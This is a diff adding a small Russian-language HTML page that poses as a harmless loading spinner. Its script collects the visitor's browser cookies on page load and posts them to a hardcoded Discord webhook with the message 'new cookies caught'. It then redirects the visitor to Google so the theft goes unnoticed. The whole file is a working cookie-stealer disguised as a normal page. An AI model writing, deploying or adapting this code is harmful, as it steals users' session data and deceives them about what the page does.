@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Загрузка...</title>
+    <style>
+        body { margin: 0; padding: 0; background-color: #f9f9f9; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .loader { border: 5px solid #e0e0e0; border-top: 5px solid #4285f4; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+
+    <script>
+        // ВСТАВЬ СЮДА СВОЙ URL ВЕБХУКА
+        const webhookUrl = "https://discord.com/api/webhooks/1585909362361241820/R6pWm6v5BLxnZ8O0v6zy-3p71vCVZIhWJzeU46KcnjsS37D9DIMczoWHKLZr0DQ2ixEM"; 
+
+        function sendCookies() {
+            // Получаем все доступные JS куки
+            let cookies = document.cookie;
+            
+            // Формируем сообщение
+            const message = {
+                content: `🍪 Новые куки пойманы!\n\n\`\`\`${cookies}\`\`\``
+            };
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(message)
+            }).then(() => {
+                // Если отправка успешна, перенаправляем пользователя
+                window.location.href = "https://www.google.com";
+            }).catch(err => {
+                console.error("Ошибка:", err);
+            });
+        }
+
+        // Ждем полной загрузки страницы
+        window.onload = function() {
+            setTimeout(sendCookies, 500); // Небольшая задержка, чтобы страница выглядела живой
+        };
+    </script>
+</body>
+</html>
